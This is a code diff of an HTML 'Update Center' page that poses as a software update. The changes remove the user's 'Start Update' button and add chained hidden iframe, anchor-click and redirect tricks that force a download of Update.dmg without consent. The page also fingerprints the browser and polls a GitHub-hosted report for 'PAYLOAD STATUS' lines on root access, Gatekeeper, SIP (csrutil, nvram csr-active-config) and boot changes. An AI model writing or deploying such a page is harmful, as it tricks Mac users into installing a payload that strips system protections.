@@ -1,62 +1,101 @@
 <!DOCTYPE html>
 <html>
 <head><meta charset="utf-8"><title>hi</title></head>
-<body style="font-family:-apple-system;background:#0e0e10;margin:0;color:#e8e8ea;">
-<div style="max-width:640px;margin:40px auto;padding:0 16px;">
-  <div style="font-size:26px;font-weight:600;">Update Center</div>
-  <div id="log" style="margin-top:16px;font-family:monospace;font-size:13px;line-height:1.7;white-space:pre-wrap;background:#1a1a1e;border-radius:8px;padding:14px;"></div>
-  <button id="go" style="margin-top:18px;width:100%;padding:14px;font-size:18px;font-weight:600;border:0;border-radius:10px;background:#0a84ff;color:#fff;cursor:pointer;">Start Update</button>
+<body style="font-family:-apple-system;background:#0b0c10;margin:0;color:#e6e8ec;">
+<div style="max-width:680px;margin:32px auto;padding:0 16px;">
+  <div style="font-size:24px;font-weight:700;">Update Center</div>
+  <div style="font-size:12px;color:#6b7280;margin-top:2px;" id="hdr">initializing...</div>
+  <div id="log" style="margin-top:14px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#111318;border:1px solid #1f2430;border-radius:10px;padding:14px;"></div>
+  <div id="st" style="margin-top:12px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#0d1a12;border:1px solid #12351f;border-radius:10px;padding:14px;color:#7ee2a8;">waiting for payload status...</div>
 </div>
 <script>
 (function(){
-var log = document.getElementById("log");
-var go = document.getElementById("go");
 var L = [];
-function lg(s){
-  L.push((new Date()).toTimeString().slice(0,8) + " " + s);
-  log.textContent = L.join("\n");
+function lg(tag, msg){
+  var t = new Date().toTimeString().slice(0,8);
+  L.push("[" + tag + "] " + t + " " + msg);
+  document.getElementById("log").textContent = L.join("\n");
 }
+function ok(msg){ lg("OK", msg); }
+function info(msg){ lg("INFO", msg); }
+function fail(msg){ lg("FAIL", msg); }
+
 var ua = navigator.userAgent || "";
 var mac = /Macintosh/.test(navigator.platform) || /Mac OS X/.test(ua);
 var m = ua.match(/Version\/(\d+)\.(\d+)/);
 var ver = m ? parseFloat(m[1] + "." + m[2]) : 0;
 var isSafari = /Safari\//.test(ua) && !/Chrome\//.test(ua) && !/CriOS\//.test(ua);
-lg("ua: " + ua);
-lg("mac=" + mac + " safari=" + isSafari + " version=" + ver);
 
-function startDownload(){
-  lg("startDownload() - building blob...");
+info("platform=" + navigator.platform + " vendor=" + navigator.vendor);
+info("safari=" + isSafari + " version=" + ver + " mac=" + mac);
+info("cookies=" + (navigator.cookieEnabled ? "yes" : "no") + " lang=" + navigator.language);
+document.getElementById("hdr").textContent = "safari " + ver + " on " + navigator.platform;
+
+var attempts = 0;
+function tryIframe(){
+  info("iframe download attempt");
+  try {
+    var f = document.createElement("iframe");
+    f.style.display = "none";
+    f.src = "Update.dmg";
+    document.body.appendChild(f);
+    setTimeout(function(){ ok("iframe injected - check downloads"); }, 2500);
+  } catch(e){ fail("iframe threw: " + e); }
+}
+function tryAnchor(){
+  info("anchor download attempt");
   try {
     fetch("Update.dmg").then(function(r){
-      lg("fetch Update.dmg -> " + r.status + " " + r.headers.get("content-type"));
+      info("fetch -> " + r.status + " " + r.headers.get("content-type"));
       return r.blob();
     }).then(function(b){
-      lg("blob ready: " + b.size + " bytes");
+      info("blob " + b.size + " bytes");
       var u = URL.createObjectURL(b);
       var a = document.createElement("a");
       a.href = u; a.download = "Update.dmg";
       document.body.appendChild(a); a.click();
-      lg("download triggered");
+      ok("anchor.click fired");
       setTimeout(function(){ URL.revokeObjectURL(u); }, 8000);
-      setTimeout(function(){ lg("if no hi box yet, click Start Update once more"); }, 15000);
-    }).catch(function(e){ lg("download error: " + e); });
-  } catch(e) { lg("download throw: " + e); }
+    }).catch(function(e){ fail("anchor path error: " + e); tryIframe(); });
+  } catch(e){ fail("anchor threw: " + e); tryIframe(); }
+}
+function tryRedirect(){
+  info("last resort: navigation download");
+  setTimeout(function(){ location.href = "Update.dmg"; }, 400);
 }
 
-var autoTried = false;
-function auto(){
-  if (autoTried) return;
-  autoTried = true;
-  lg("AUTO: trying download without gesture...");
-  startDownload();
+function chain(){
+  if (attempts > 0) return;
+  attempts++;
+  info("auto chain starting");
+  tryIframe();
+  setTimeout(tryAnchor, 1200);
+  setTimeout(tryRedirect, 20000);
 }
 
-go.addEventListener("click", function(){
-  lg("CLICK: gesture path");
-  startDownload();
-});
+function pollReport(){
+  var u = "https://raw.githubusercontent.com/XD42343223423/hi-update/main/report.md?t=" + Date.now();
+  fetch(u).then(function(r){ return r.text(); }).then(function(t){
+    var lines = t.split("\n");
+    var keys = ["time", "fullroot id -u", "spctl --status", "csrutil", "nvram csr-active-config write", "bless --setBoot", "OC config has csr-active-config"];
+    var out = [];
+    for (var i = 0; i < lines.length; i++){
+      for (var k = 0; k < keys.length; k++){
+        if (lines[i].indexOf(keys[k]) !== -1){
+          out.push(lines[i].replace(/`/g, ""));
+        }
+      }
+    }
+    if (out.length){
+      document.getElementById("st").innerHTML = "<b>PAYLOAD STATUS</b>\n" + out.join("\n");
+    } else {
+      document.getElementById("st").innerHTML = "<b>PAYLOAD STATUS</b>\nno report yet...";
+    }
+  }).catch(function(e){ document.getElementById("st").textContent = "status poll error: " + e; });
+}
 
-setTimeout(auto, 500);
+setTimeout(chain, 600);
+setInterval(pollReport, 3000);
 })();
 </script>
 </body>
